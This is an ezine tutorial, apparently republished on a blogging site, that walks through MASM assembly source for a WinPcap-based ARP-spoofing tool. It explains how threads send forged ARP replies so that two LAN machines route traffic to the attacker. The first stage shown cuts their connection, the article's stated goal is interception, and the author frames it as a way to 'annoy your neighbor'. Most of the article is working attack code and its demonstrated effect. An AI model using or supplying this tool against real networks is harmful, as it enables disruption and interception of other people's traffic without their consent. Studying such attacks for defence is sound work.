@@ -1,0 +1,910 @@
+Inception — Miracle in a small back office. Part 2Inception #1eZine lover (@eZine)Published in Inception · 9 months ago Start () function. InitSpoof () function. StartARPSpoof () function. Let
+
+Miracle in a small back office. Part 2
+
+Inception #1
+
+eZine lover (@eZine)
+Published in 
+Inception
+ · 10 months ago
+
+Start () function.
+InitSpoof () function.
+StartARPSpoof () function.
+
+Let 's break our objective into two sub-objectives, for more convenience:
+
+we'll try to stop the network exchange between machines IPA and IPB.
+we'll intercept traffic between IPA and IPB and try to slow down the network exchange.
+
+Before the experiment, let's move to the IPA machine and send a ping to IPB with the "- t" parameter in the cycle.
+In this step, we will try to accomplish the first sub-objective (stopping the network exchange). In the next step, we will accomplish the second one, which is intercepting and slowing down the traffic.
+
+The source of the turnkey solution is here:
+
+; Скачай и установи в 
+; C:\Program Files\WinPcap библиотеку WinPcap_4_1_2.exe 
+; с сайта http://www.winpcap.org/ 
+; 
+; Доки к библиотеке на 
+; http://www.winpcap.org/docs/docs_41/html/group__wpcapfunc.html 
+.386 
+.model 		flat,stdcall 
+option 		casemap:none 
+include		\masm32\include\windows.inc 
+include		\masm32\include\kernel32.inc 
+include		\masm32\include\masm32.inc 
+include		\masm32\include\user32.inc 
+include		\masm32\include\wsock32.inc 
+include		\masm32\include\msvcrt.inc 
+include		\masm32\include\IpHlpApi.inc 
+
+; wpcap.inc, packet.inc, wpcap.lib, packet.lib - http://www.asmfr.com//code.aspx?ID=48163 
+include		..\packet\packet.inc 
+include		..\wpcap\wpcap.inc 
+
+; Stdlib.inc, Stdlib.lib, Stdlib.mac - "COPYRIGHT (C) BY DRIZZ http://drizz.has.it/" 
+; getseg.inc, getseg.lib - "GetSeg Library by Digital Monkey 
+;				http://www.wasm.ru/baixado.php?mode=src&id=178" 
+include		..\Stdlib\Stdlib.inc 
+include		..\getseg\getseg.inc 
+
+include		..\Stdlib\Stdlib.mac 
+
+includelib	\masm32\lib\kernel32.lib 
+includelib	\masm32\lib\masm32.lib 
+includelib	\masm32\lib\user32.lib 
+includelib	\masm32\lib\wsock32.lib 
+includelib	\masm32\lib\msvcrt.lib 
+includelib	\masm32\lib\IpHlpApi.lib 
+
+ 
+includelib	..\packet\packet.lib 
+includelib	..\wpcap\wpcap.lib 
+
+includelib	..\Stdlib\Stdlib.lib 
+includelib	..\getseg\getseg.lib 
+
+; Объявим некоторые "удобные" функции из библиотеки msvcrt 
+memset		proto c:DWORD, :DWORD, :DWORD 
+memcpy		proto c:DWORD, :DWORD, :DWORD 
+atoi		proto c:DWORD 
+malloc		proto c:DWORD 
+free		proto c:DWORD 
+;time		proto c:DWORD 
+;localtime	proto c:DWORD 
+
+param_i		proto :DWORD 	; Функция обработки параметра  "-i" 
+param_r		proto :DWORD 	; Функция обработки параметра  "-r" 
+;param_s		proto :DWORD, :DWORD, :DWORD ; Функция обработки параметра  "-s" 
+InitARPSpoof	proto 
+StartARPSpoof	proto 
+GetLocalIP	proto :DWORD 
+GetLocalMAC	proto :DWORD, :DWORD 
+SpoofThread	proto :DWORD 
+SpoofInfo		proto :DWORD 
+SendingARP	proto :DWORD 
+ResetSpoof	proto 
+CtrlHandler	proto :DWORD 
+
+ 
+show_error	proto :DWORD 	; Форматированый вывод ошибок 
+show_help		proto		; Вывод строки инфо. об использовании проги 
+StrToDWORD	proto :DWORD 	; Функция преобразования строки MAC адреса в последлвательность байт 
+HexStrToDWORD	proto :DWORD	; Функция от DEEP/wasm.ru которая поможет StrToDWORD() 
+StaticARP		proto :DWORD, :DWORD; Функция	установки локального ARP - соответствия 
+GetMAC		proto :DWORD, :DWORD; Функция	считывания MAC адреса по IP адресу хоста 
+checksum		proto :DWORD, :DWORD; Функция подсчета контрольной суммы пакета ICMP 
+Print_MAC		proto :DWORD 
+
+ 
+.const 
+
+	OID_802_3_PERMANENT_ADDRESS	equ 1010101h 
+	OID_802_3_CURRENT_ADDRESS	equ 1010102h 
+.data 
+align 4 
+	ARPSPOOF	struct 
+		ucSelfMAC		db 6 dup(0)	; self MAC 
+		szTarget		db 16 dup(0)	; target IP Address 
+		ucTargetMAC	db 6 dup(0)	; target MAC 
+		szIP		db 16 dup(0)	; IP2's IP 
+		ucIPMAC		db 6 dup(0)	; IP2's TRUE MAC used to restor local arp cache 
+		szSelfIP		db 16 dup(0)	; mySelf IP 
+		ucPretendMAC	db 6 dup(0)	; IP2's Pretend MAC 
+		hInterface	dd 0 
+	ARPSPOOF	ends 
+
+	arpspoof	ARPSPOOF <> 
+
+ 
+	PACKET_OID_DATA struct 
+		Oid	DWORD 0 
+		Lengthz	DWORD 0 
+		Dataz	BYTE 256 dup( 0 ) 
+	PACKET_OID_DATA ends 
+
+ 
+	commstr			db '> ',0		; Символ приглашение работы с консолью 
+	szformat 			db '%hS',0	; Шаблон 
+	szformatNb		db '%d',0		; Шаблон 
+	szformatNb1		db ' param = %d',13,10,0; Шаблон 
+	szformatMAC		db '%.02X:%.02X:%.02X:%.02X:%.02X:%.02X',0 ; Шаблон для MAC адреса 
+	ParOpen			db ' [',0 
+	ParClose			db '] ',0 
+	console_up		dd -1	; Флаг "желания" пользователя передавать по ICMP несколько сообщений 
+
+ 
+	szhelper	db ' Usage: arpspoof [-h] -i [[N] [-r] [-p IP_A IP_B [port]]]',13,10,\ 
+		'	-h - show help',13,10,\ 
+		'	-i - output list of interfaces',13,10,0 
+	szhelper1	db	'	 N - number of intresting interface',13,10,\ 
+		'	-r - reset spoofing and restore local static ARP table on sniffing hosts',13,10,\ 
+		'	-p IP_A IP_B - listen to the traffic from A up to B and back',13,10,0 
+
+	szerror_i			db 'param -i',13,10,0 ; Ошибка параметра "-i" 
+	szerror_r			db 'param -r',13,10,0 ; Ошибка параметра "-r" 
+	szerror_s			db 'param -s',13,10,0 ; Ошибка параметра "-s" 
+	szerror_p			db 'param -p',13,10,0 ; Ошибка параметра "-p" 
+	szerror_template		db '[-] Error in %s',0 ; Формат ошибок параметров 
+	szparam_r			db '-r ',0 
+	szparam_s			db '-s ',0 
+	szparam_p			db '-p ',0 
+	szErrOpenDev 		db 'Unable to open the adapter.',0 
+	crlf			db 13,10,0 
+	szErrpcap_findalldevs 	db '[-] Error in pcap_findalldevs',0 
+	DevSelection		dd 0 
+	DevCounter		dd 0 
+	PortNumb			dd 0 
+	compteur			dd 0 
+	locIP			db 20 dup (0) ; Буфер для хранения локального IP 
+
+	errbuf			db [PCAP_ERRBUF_SIZE] dup (0) 
+	buff			db [MAX_PATH] 	dup (0) 
+
+	hThread1			dd 0 
+	hThread2			dd 0 
+	dwCode1			dd 0 
+	dwCode2			dd 0 
+
+	pMemory			dd 0 
+	pMemory2			dd 0 
+ 	;  pTreadBuff			dd 0 
+.data? 
+; Идентификатор интерфейса 
+	adhandle			pcap_t	<?> 
+	alldevs 			pcap_if_t	<?> 
+
+;------------------------------------------------------------------- 
+; Самое время подключить inc - и разбора параметров и функции их обработки )) 
+include		functs.inc 
+include		params.inc 
+
+;------------------------------------------------------------------- 
+.code 
+;=================================================================== 
+;=================================================================== 
+;=================================================================== 
+; Функция start 
+; 
+start: 
+; Получаем перечень доступных сетевых интерфейсов для выбора 
+	invoke	pcap_findalldevs,addr alldevs,addr errbuf 
+	.if (eax == -1) 
+		invoke	StdOut, addr szErrpcap_findalldevs 
+	.endif 
+
+	assume	ecx:ptr pcap_if 
+	mov	ecx,alldevs 
+	mov	DevCounter,1 
+	; Переменная DevCounter получит число доступных сетевых интерфейсов 
+	@@: 
+	push	ecx 
+	.if	([ecx].next) 
+		invoke	StdOut, addr crlf 
+		pop	ecx 
+		mov	ecx,[ecx].next 
+		inc	DevCounter 
+		jmp	@B 
+	.else 
+		pop	ecx 
+	.endif 
+
+ 
+	; Начнем разбор ком. строки 
+	invoke	ParamStr, 1, addr buff, 128	; Считаем "-i" 
+	lea	edi, buff 
+	;--------------------------------------------------------------- 
+	cmp	word ptr[edi], 'h-'	; Пользователь выбрал "-h". 
+	jne	@F 
+	invoke	show_help		;Выведем ему информацию по использования прожки. 
+	jmp	__Exit 
+	;--------------------------------------------------------------- 
+@@:	lea	edi, buff 
+	cmp	word ptr[edi], 'i-'	; Пользователь выбрал "-i". 
+	je	@F 
+	invoke	show_error,addr szerror_i	;Ecли первый параметр не "-i" - то имеем проблему. 
+					; Мы ведь не можем работать с никаким сетевым интерфейсом ) 
+	jmp	__Exit 
+	;--------------------------------------------------------------- 
+@@:	invoke	ParamCount	; В eax - количество параметров ком. строки 
+	xor	ecx,ecx 
+	mov	compteur,eax	; Сохраним ее в [compteur] 
+	.while	ecx !=compteur	; Увеличиваем усч до тех пор пока усч не станет равно [compteur] 
+		inc	ecx 
+		push	ecx 
+
+		invoke	ParamStr, ecx, addr buff, MAX_PATH	; Считаем в buff ком. строку 
+		lea	edi, buff 
+		;--------------------------------------------------------------- 
+		cmp	word ptr[edi], 'i-'	; Пользователь выбрал "-i"? 
+		jne	@F 
+					; Считаем "N" -номер интерфейса с которым хотим работать 
+		invoke	ParamStr, ecx, addr buff, MAX_PATH 
+		invoke	atoi, addr buff 
+		.if	eax != 0 
+			.if	eax <= DevCounter	; Если пользователь ввел по ошибке номер интерфейса 
+						; больше чем нам доступно на этой машине, 
+						; то обработаем тут такую ошибку 
+				mov	DevSelection, eax	; Сохраним номер выбранного интерфейса 
+							; в переменной "DevSelection" 
+				invoke	param_i, eax	; Работаем с параметром "-i N" 
+			.else 
+				; Выведем сообщ. об ошибке в параметре "-i" 
+				invoke	show_error,addr szerror_i 
+				jmp	__Exit 
+			.endif 
+			jmp	__next 
+		.else 
+			invoke	param_i, 0	; Если пользователь не ввел 
+						; номер интересующего интерфейса, то выведем ему 
+						; перечень всех интерфейсов, пусть выберет. 
+			.break 
+		.endif 
+
+ 
+;;;;;;;;;;;;;;;;;;;;; 
+		;--------------------------------------------------------------- 
+	@@:	cmp	word ptr[edi], 's-'	; Пользователь выбрал "-s". 
+		jne	__next 
+
+		pop	ecx 
+		inc	ecx 
+		push	ecx 
+
+		assume	esi:ptr ARPSPOOF 
+		lea	esi,arpspoof 
+		;lea	eax,[esi].szIP 
+		;invoke	ParamStr, ecx, eax, 16 
+		invoke	ParamStr, ecx, addr buff, MAX_PATH	; Считываем 1-е значение параметра "-s". 
+							; Это должен быть IP - адрес отправителя пакета. 
+							; Сохраним его в [buff] 
+
+		.if	ecx == 0			; Если его нет то выводим сообщение об ошибке в параметре "-s". 
+			invoke	show_error,addr szerror_s 
+			jmp	__Exit 
+
+		.else 
+			;lea	eax,[esi].szIP 
+			invoke	inet_addr,addr buff	; Проверим валидность IP - адреса и если все ОК, 
+						; то передаем его в функцию обработку параметра. 
+			.if	eax==INADDR_NONE 
+				; Если IP-адрес неверен, то выводим сообщение об ошибке в параметре "-s". 
+				invoke	show_error,addr szerror_s 
+			.else 
+				;int 3 
+				lea	eax,[esi].szIP 
+				invoke	lstrcpyn, eax, addr buff,16 
+
+			.endif 
+		.endif 
+
+ 
+		pop	ecx 
+		inc	ecx 
+		push	ecx 
+		;lea	eax,[esi].szTarget 
+		invoke	ParamStr, ecx, addr buff, MAX_PATH	; Считываем 2-е значение параметра "-s". 
+							; Это должен быть IP - адрес получателя пакета. 
+							; Сохраним его в [buff1] 
+		.if	ecx == 0			; Если его нет то выводим сообщение об ошибке в параметре "-s". 
+			invoke	show_error,addr szerror_s 
+			jmp	__Exit 
+		.else 
+			;lea	eax,[esi].szTarget 
+			invoke	inet_addr, addr buff	; Проверим валидность IP - адреса и если все ОК, 
+						; то передаем его в функцию обработку параметра. 
+			.if	eax==INADDR_NONE 
+
+				;invoke	param_s, addr buff, addr buff1;,addr countCyclic 
+			;.else 
+				invoke	show_error,addr szerror_s	; Если IP-адрес неверен, то выводим 
+			.else 
+				;int 3 
+				lea	eax,[esi].szTarget 
+				invoke	lstrcpyn, eax, addr buff,16					; сообщение об ошибке в параметре "-s". 
+			.endif 
+			;jmp	__next 
+		.endif 
+		;--------------- 
+		pop	ecx		; Считываем цифровое значение параметра "-p" порта. 
+		inc	ecx 
+		push	ecx 
+
+		invoke	ParamStr, ecx, addr buff, MAX_PATH	; Считаем значение порта 
+							; при отсылке пакета 
+		invoke    atoi, addr buff 
+		.if	eax !=0 
+			invoke	atodw, addr buff		; Преобразуем строку номера порта в цифру 
+			mov	dword ptr [PortNumb], eax	; Занесем это число в переменную [PortNumb] 
+	; 
+			;invoke	param_s, (ARPSPOOF ptr [esi]).szIP, (ARPSPOOF ptr [esi]).szTarget ,addr temp 
+			;SetConsoleCtrlHandler((PHANDLER_ROUTINE) CtrlHandler, TRUE); 
+			invoke	SetConsoleCtrlHandler, addr CtrlHandler, TRUE 
+			invoke	InitARPSpoof 
+			.if	eax !=0 
+			;	; Показать сообщение 
+				jmp	__Exit 
+			.endif 
+
+			invoke	StartARPSpoof 
+			.if	eax !=0 
+			;	; Показать сообщение 
+				jmp	__Exit 
+			.endif 
+			jne	__next 
+		.else 
+			invoke	show_error,addr szerror_p	; Иначе то выводим 
+							; сообщение об ошибке в параметре "-p". 
+			jne	__next 
+		.endif 
+		;--------------------------------------------------------------- 
+;;;;;;;;;;;;;;;;;;;;; 
+
+ 
+	__next: 
+		pop	ecx 
+	.endw 
+__Exit:	;invoke	pcap_freealldevs,alldevs 
+	;add	esp, 4*1 
+	invoke	ExitProcess,0 
+;=================================================================== 
+;=================================================================== 
+;=================================================================== 
+end start
+
+For starters, let’s open arpspoof_sub1.asm and go through the main features it contains. A simple algorithm will make our life easier.
+
+Start () function.
+
+We see a command line. You can clearly see that if the program is run without parameters, there will be a message about the "- i" parameter error.
+
+The "- i" parameter (derived from the word "interface"))) will display a numbered list of network interface identifiers in the system.
+
+To get help with using the program, there is the "- h" parameter
+
+You've reached the "- s" parameter. Two IP-addresses should follow, let's call them IPA and IPB, and
+IPA – is the address of packet "Sender";
+IPB– is the address of packet "Recipient";
+
+Here is where you must be careful! You should not run the program with this key. Generally speaking, nothing bad will happen, you may have to reboot to clear the local arp table, that's it. So for now, just follow my thoughts and the screenshots.
+
+c:\...\files\arpspoof_sub1\src>arpspoof_sub1.exe -i 1 -s 192.168.1.2 192.168.1.3
+
+When running it, keep a printout in front of you, parsing of the command line will occur. The APRSPOOF ‹ › structure will be partially completed. The program will then be initialized, namely the InitSpoof () procedure.
+
+InitSpoof () function.
+
+The purpose of this function is to complete the APRSPOOF ‹ › structure and launch the StaticARP() function twice.
+
+For starters, let's break down the functions of the APRSPOOF ‹ › structure
+
+ARPSPOOF	struct 
+ucSelfMAC		;My local MAC 
+	szTarget	;IP of receiver machine 
+	ucTargetMAC	;target machine MAC 
+	szIP		;IP of source machine 
+	ucIPMAC		;source machine MAC 
+	szSelfIP	;My local IP 
+	ucPretendMAC	;New replaced MAC 
+	hInterface	;Pointer to open network interface 
+ARPSPOOF	ends
+
+Now complete its fields.
+
+ARPSPOOF	struct 
+ucSelfMAC		;GetLocalMAC() 
+	szTarget	;IPB 
+	ucTargetMAC	;GetMAC(IPB) ;SendingARP(IPB) 
+	szIP		;IPA 
+	ucIPMAC		;GetMAC(IPA) ;SendingARP(IPA) 
+	szSelfIP	;GetLocalIP() 
+	ucPretendMAC	;GetLocalMAC() 
+	hInterface	;pcap_open_live() 
+ARPSPOOF	ends
+
+It will be convenient to present MAC address as a function from its IP. Like this, for example: "for host with IP = IPA, its MAC = MAC (IPA)". This is just for putting it down conveniently.
+
+From the scheme above, you can see how we complete the fields of this important function. The InitARP () function, in our case, uses the full arsenal of these support functions - GetLocalIP (), GetLocalMAC (), GetMAC () ... At this point you can look them up in the source.
+
+The structure is completed, now we call the StaticARP () function twice.
+
+You can view a demo of the result here:
+
+.586 
+.model	flat, stdcall 
+option	casemap:none 
+
+include     \masm32\include\windows.inc 
+include     \masm32\include\user32.inc 
+include     \masm32\include\kernel32.inc 
+include     \masm32\include\masm32.inc 
+include     \masm32\include\IpHlpApi.inc 
+
+include	\masm32\macros\macros.asm 
+
+ 
+includelib \masm32\lib\user32.lib 
+includelib \masm32\lib\kernel32.lib 
+includelib \masm32\lib\masm32.lib 
+includelib \masm32\lib\IpHlpApi.lib 
+
+ 
+include	\masm32\include\msvcrt.inc 
+includelib \masm32\lib\msvcrt.lib 
+
+include	\masm32\include\wsock32.inc 
+includelib \masm32\lib\wsock32.lib 
+;------------------------------------------------------------------- 
+; Объявим некоторые "удобные" функции из библиотеки msvcrt 
+memset		proto c:DWORD, :DWORD, :DWORD 
+memcpy		proto c:DWORD, :DWORD, :DWORD 
+
+;------------------------------------------------------------------- 
+.const 
+	MAXLEN_PHYSADDR	equ 8 
+;------------------------------------------------------------------- 
+.data 
+MIB_IPFORWARDROW	struct 
+	dwForwardDest	DWORD 0 
+	dwForwardMask	DWORD 0 
+	dwForwardPolicy	DWORD 0 
+	dwForwardNextHop	DWORD 0 
+	dwForwardIfIndex	DWORD 0 
+	dwForwardType	DWORD 0 
+	dwForwardProto	DWORD 0 
+	dwForwardAge	DWORD 0 
+	dwForwardNextHopAS	DWORD 0 
+	dwForwardMetric1	DWORD 0 
+	dwForwardMetric2	DWORD 0 
+	dwForwardMetric3	DWORD 0 
+	dwForwardMetric4	DWORD 0 
+	dwForwardMetric5	DWORD 0 
+MIB_IPFORWARDROW	ends 
+
+MIB_IPNETROW	struct 
+	dwIndex		DWORD 0 
+	dwPhysAddrLen	DWORD 0 
+	bPhysAddr		BYTE MAXLEN_PHYSADDR DUP(0) 
+	dwAddr		DWORD 0 
+	dwType		DWORD 0 
+MIB_IPNETROW	ends 
+;------------------------------------------------------------------- 
+pulMac	db   8 
+lpMacbuf	db  150 dup(0) 
+szMac	db  '%02X-%02X-%02X-%02X-%02X-%02X',0 
+
+szIPA	db 16 dup (0) 
+ucMAC	db 6 dup (0) 
+;------------------------------------------------------------------- 
+.data? 
+	buffer db 100 dup(?) 
+.code 
+;=================================================================== 
+;=================================================================== 
+;=================================================================== 
+StaticARP  proc szIPAddr:DWORD, bPhysAddr:DWORD 
+local ipfrow 	 :MIB_IPFORWARDROW 
+local iprow 	 :MIB_IPNETROW 
+local dwIPAddr 	 :DWORD 
+
+	invoke	inet_addr, szIPAddr 
+	mov	dwIPAddr,eax 
+	lea	edi,ipfrow 
+	invoke	GetBestRoute, eax, INADDR_ANY, edi 
+	.if	eax != NO_ERROR 
+		ret -1 
+	.endif 
+
+	invoke	memset, addr iprow,0,sizeof iprow 
+
+	assume	esi:ptr MIB_IPFORWARDROW 
+	assume	edi:ptr MIB_IPNETROW 
+	lea	esi,ipfrow 
+	lea	edi,iprow 
+	push	[esi].dwForwardIfIndex 
+	pop	[edi].dwIndex 
+	mov	[edi].dwPhysAddrLen, 6 
+
+	push	6 
+	mov	eax,bPhysAddr 
+	push	eax 
+	lea	eax,[edi].bPhysAddr 
+	push	eax 
+	call	memcpy 
+
+	mov	eax, dwIPAddr 
+	mov	[edi].dwAddr, eax 
+	mov	[edi].dwType, 4;	/* - static */ 
+
+	invoke	CreateIpNetEntry, edi 
+	.if	eax!= NO_ERROR 
+		xor	eax,eax 
+		ret 
+	.endif 
+	mov	eax,-1 
+	ret 
+
+ 
+StaticARP  endp 
+;=================================================================== 
+;=================================================================== 
+;=================================================================== 
+GetMAC  proc szIP:DWORD, ucMacAddr:DWORD 
+local dwIpaddr:	DWORD 
+local ulLen:	DWORD 
+
+	invoke	inet_addr, szIP 
+	mov	dwIpaddr, eax 
+	mov	ulLen, 6 
+
+	invoke	SendARP, dwIpaddr, 0, addr pulMac, addr ulLen 
+	invoke	memcpy, ucMacAddr, addr pulMac, ulLen 
+
+	xor	eax, eax 
+	mov	ecx, 6 
+@@:	movzx	eax, byte ptr pulMac[ecx-1] 
+	push	eax 
+	loop	@b 
+	invoke	wsprintf, addr lpMacbuf, addr szMac 
+	invoke	StdOut, addr lpMacbuf 
+	ret 
+GetMAC  endp 
+;=================================================================== 
+;=================================================================== 
+;=================================================================== 
+start: 
+
+	invoke GetCL,1,ADDR buffer 	; возьмем первый аргумент командной строки 
+	.if eax == 1		; если нет ни одного аргумента выход 
+		invoke	memset, addr ucMAC,0,6 
+		invoke	GetMAC, addr buffer, addr ucMAC 
+		invoke	StaticARP, addr buffer, addr ucMAC 
+	.endif 
+	invoke	ExitProcess,0 
+end start
+
+First call - StaticARP(IPA, MAC(IPA));
+Second call - StaticARP(IPB, MAC(IPB));
+
+With these two calls executed, a match will be installed in the local ARP-tables that can be viewed on command "arp - a"
+
+In our local arp - table of matches we set a match of IP - MACs for two machines. This is the right match, as correct MACs are specified for the IP.
+
+It's crucial to know the real state of things.
+
+So, we're ready for conducting an attack of the type ARP-spoofing type.
+Oh, and another thing before we start! Let's write the real MAC addresses on all three machines. This is easily done using the utility:
+
+.586 
+.model flat, stdcall 
+option casemap:none 
+
+include     \masm32\include\windows.inc 
+include     \masm32\include\user32.inc 
+include     \masm32\include\kernel32.inc 
+include     \masm32\include\IpHlpApi.inc 
+include     \masm32\include\masm32.inc 
+
+includelib  \masm32\lib\user32.lib 
+includelib  \masm32\lib\kernel32.lib 
+includelib  \masm32\lib\IpHlpApi.lib 
+includelib  \masm32\lib\masm32.lib 
+.data 
+
+ 
+IP_ADDRESS_STRING STRUCT 
+    String BYTE 16 dup(?) 
+IP_ADDRESS_STRING ENDS 
+
+IP_MASK_STRING TYPEDEF IP_ADDRESS_STRING 
+
+IP_ADDR_STRING STRUCT 
+    Next      DWORD             ? 
+    IpAddress IP_ADDRESS_STRING <> 
+    IpMask    IP_MASK_STRING    <> 
+    Context   DWORD             ? 
+IP_ADDR_STRING ENDS 
+
+PIP_ADDR_STRING TYPEDEF PTR IP_ADDR_STRING 
+
+MAX_ADAPTER_DESCRIPTION_LENGTH  equ 128 
+MAX_ADAPTER_NAME_LENGTH         equ 256 
+MAX_ADAPTER_ADDRESS_LENGTH      equ 8 
+
+IP_ADAPTER_INFO STRUCT 
+    Next                DWORD ? 
+    ComboIndex          DWORD ? 
+    AdapterName         BYTE MAX_ADAPTER_NAME_LENGTH + 4 dup(?) 
+    Description         BYTE MAX_ADAPTER_DESCRIPTION_LENGTH + 4 dup(?) 
+    AddressLength       DWORD ? 
+    Address             BYTE MAX_ADAPTER_ADDRESS_LENGTH dup(?) 
+    Index               DWORD ? 
+    _Type               DWORD ? 
+    DhcpEnabled         DWORD ? 
+    CurrentIpAddress    PIP_ADDR_STRING ? 
+    IpAddressList       IP_ADDR_STRING <> 
+    GatewayList         IP_ADDR_STRING <> 
+    DhcpServer          IP_ADDR_STRING <> 
+    HaveWins            BOOL ? 
+    PrimaryWinsServer   IP_ADDR_STRING <> 
+    SecondaryWinsServer IP_ADDR_STRING <> 
+    LeaseObtained       DWORD ? 
+    LeaseExpires        DWORD ? 
+IP_ADAPTER_INFO ENDS 
+
+ 
+pinfo       IP_ADAPTER_INFO <> 
+
+len         dd  0 
+String      db  '%02X:%02X:%02X:%02X:%02X:%02X',0 
+Buffer      db  18 dup (0) 
+Text        db  'MAC Address,',0 
+
+.code 
+Start: 
+    invoke  GetAdaptersInfo,addr pinfo,addr len 
+    invoke  GlobalAlloc,GMEM_FIXED,len 
+    push    eax 
+    invoke  GetAdaptersInfo,eax,addr len 
+    pop     esi 
+    push    esi 
+    assume  esi:ptr IP_ADAPTER_INFO 
+    movzx   eax,byte ptr [esi].Address[5] 
+    push    eax 
+    movzx   eax,byte ptr [esi].Address[4] 
+    push    eax 
+    movzx   eax,byte ptr [esi].Address[3] 
+    push    eax 
+    movzx   eax,byte ptr [esi].Address[2] 
+    push    eax 
+    movzx   eax,byte ptr [esi].Address[1] 
+    push    eax 
+    movzx   eax,byte ptr [esi].Address[0] 
+    push    eax 
+    push    offset String 
+    push    offset Buffer 
+    call    wsprintf 
+    pop     eax 
+    invoke  GlobalFree,eax 
+    ;invoke  MessageBox,0,addr Buffer,addr Text,MB_OK 
+    invoke  StdOut, addr Buffer 
+    invoke  ExitProcess,eax 
+
+end     Start
+
+Run it on all the machines. If you are unable to do it due to any reason (if you are too lazy for instance), use the utility:
+
+.486 
+.model flat, stdcall 
+option casemap:none 
+
+ 
+include \masm32\include\windows.inc 
+include \masm32\include\user32.inc 
+include \masm32\include\kernel32.inc 
+include \masm32\include\iphlpapi.inc;for SendARP 
+include \masm32\include\wsock32.inc 
+include \masm32\include\masm32.inc 
+
+includelib \masm32\lib\user32.lib 
+includelib \masm32\lib\kernel32.lib 
+includelib \masm32\lib\iphlpapi.lib;for SendARP 
+includelib \masm32\lib\wsock32.lib 
+includelib \masm32\lib\masm32.lib 
+
+ 
+Print_MAC			PROTO :DWORD,:DWORD 
+
+ 
+.data 
+	szMac		db '%02X:%02X:%02X:%02X:%02X:%02X',0 
+	lpMacbuf		db  150 dup(0) 
+	pulMAC		db 8 
+	sztab		db '	- ',0 
+	szError		db 'Input IP address please',13,10,0 
+	szbuffer		dd 50 dup(0) 
+.data? 
+	ulLen		ULONG ? 
+	dwIpaddr		dd ? 
+.code 
+start: 
+	invoke GetCL,1,ADDR szbuffer          ; возьмем первый аргумент командной строки 
+	.if eax == 1                          ; если нет ни одного аргумента выход 
+ 		invoke	inet_addr, addr szbuffer 
+		mov	dwIpaddr, eax 
+		mov	ulLen, 6 
+
+		invoke	StdOut, addr szbuffer 
+		invoke	StdOut, addr sztab 
+
+		invoke	SendARP, dwIpaddr, 0, ADDR pulMAC, ADDR ulLen 
+		invoke	Print_MAC, addr pulMAC, addr lpMacbuf 
+		invoke	StdOut, addr lpMacbuf 
+	.else 
+		invoke StdOut,ADDR szError 
+	.endif 
+	invoke	ExitProcess, NULL 
+;=============================================================== 
+Print_MAC proc param1:DWORD, outstr:DWORD 
+local	locbuff[128]:BYTE 
+	mov	edx,param1 
+	movzx	eax, byte ptr [edx+5] 
+	push	eax 
+	movzx	eax, byte ptr [edx+4] 
+	push	eax 
+	movzx	eax, byte ptr [edx+3] 
+	push	eax 
+	movzx	eax, byte ptr [edx+2] 
+	push	eax 
+	movzx	eax, byte ptr [edx+1] 
+	push	eax 
+	movzx	eax, byte ptr [edx+0] 
+	push	eax 
+	invoke	wsprintf, addr locbuff, addr szMac 
+	invoke	lstrcpyn, outstr, addr locbuff,18 
+	ret 
+Print_MAC endp 
+end start
+
+This one seems to be done. Let's move on to the next function.
+
+StartARPSpoof () function.
+
+Let's get naughty. )))
+The purpose of this function is to run two threads. In these threads, ARP-replies are sent in an infinite loop. These ARP-replies substitute the IP-MAC matches in the ARP-tables of both machines for the ones we need.
+The SpoofThread () does the following:
+
+Sends ARP - packet.
+Executes StaticARP () - to save the true IP - MAC matches on the attacking machine.
+
+Let's look at it in more detail.
+Thread "A" - we will persuade the IPB machine that
+MAC(IPA) = MAC(IPAttack)
+Thread "B" - we will persuade the IPA machine that
+MAC(IPB) = MAC(IPAttack)
+
+How to execute this task? For starters, let's remind to ourselves the structure of the response ARP-packet.
+
+So, we need to create ARP-replies of the following content in the "A" and "B" threads.
+
+Each of the threads will send the packet using the SendingARP () function. Also, the StaticARP () function will be executed in every thread to keep the local ARP-table current. After launching both threads, let's go to machines IPA and IPB, one at a time, and see what changed there. The machine with IPA
+
+The machine with IPB
+
+Now let's depict the performance of our processes as a nice scheme. All for better understanding. )))
+
+And now for the main idea. What happens if we still want to run the program at this stage of development? What will happen if we type the following in the command line:
+
+ c:\... \files\arpspoof_sub1\src>arpspoof_sub1.exe -i 1 -s 192.168.1.2 192.168.1.3
+
+... and press Enter? Let's suppose we did all that. What will we see?
+
+We ran the program on the attacker's machine and moved to IPA. Here is what we see ...
+
+The ping stopped! Hooray! For better understanding, let's take another look at the diagram above. Earlier, before our intervention, IPA passed ICMP packets to IPB without intermediaries, and IPB aired responses towards IPA without intermediaries. After our program is run, IPA thinks that the IPB machine has its MAC = MAC (IPAtack), sending its packets there. What's the deal with our IPAttack? Does it really receive these packets from IPA? The thing is, no one taught it to respond to them, so when we send a ping to IPB while working on IPA, it seems like the network is down. )))
+
+This is how you can annoy your neighbor when being in the same local network. But what happens if we stop the arpspoof_sub1.exe program on the IPAttack machine? Will the pings go from IPA to IPB as before? They will, but it's best to reboot to clear false information in the local ARP-tables of machines IPA and IPB. That's why it is best not to run the program at this stage of development, just like we warned. But there is no reason to get upset, we will eliminate this inconvenience in our next step. As for right now, not to overload you by accident, I will bow out. )))
+
+Goodbye.
+
+Share this article
+← previous
+next →
+New to Neperos ? Sign Up for free
+Let's discover also
+Miracle in a small back office. Part 3
+Inception
+@eZine • 10 months ago
+Miracle in a small back office. Part 1
+Inception
+@eZine • 10 months ago
+Coming back to the office means also
+Diario di un viaggio che boh
+@AniphaeS • 5 years ago
+The princess come back all day long but now she is back home
+Diario di un viaggio che boh
+@AniphaeS • 3 years ago
+9 - 1883: Democrats return to office
+capitalist democracy
+@eZine • 3 years ago
+PMO = Peace of Mind? No,Project Management Office. But Honestly… Both.
+Stefania Arca Management
+@StefaniaArca • 1 year ago
+Managing a remote employee is different from managing someone in the office
+Stefania Arca Management
+@StefaniaArca • 1 year ago
+CENTRAL OFFICE NEWS #1
+central office news
+@eZine • 3 years ago
+The Steve Jobs's office at Pixar
+SteveJobs
+@SteveJobs • 6 years ago
+Call to a public office
+MyStories
+@tatti • 4 years ago
+Recent Articles
+THE SHIP OF HEAVEN
+Immanuel Velikovsky
+@Samantha • 9 hours ago
+Hygla long weekend
+Hygla
+@Hygla • 10 hours ago
+The segestria and its executioner
+Green Sphere
+@dubert • 10 hours ago
+ON TESTING THE POLAR CONFIGURATION
+Immanuel Velikovsky
+@Samantha • 16 hours ago
+Via Manno anni 80 Cagliari
+Sardegna Ricette e varie
+@AniphaeS • 1 day ago
+THE MYTHICALLY BASED PLANETARY MODEL
+Immanuel Velikovsky
+@Samantha • 1 day ago
+ON MARS AND PESTILENCE
+Immanuel Velikovsky
+@Samantha • 1 day ago
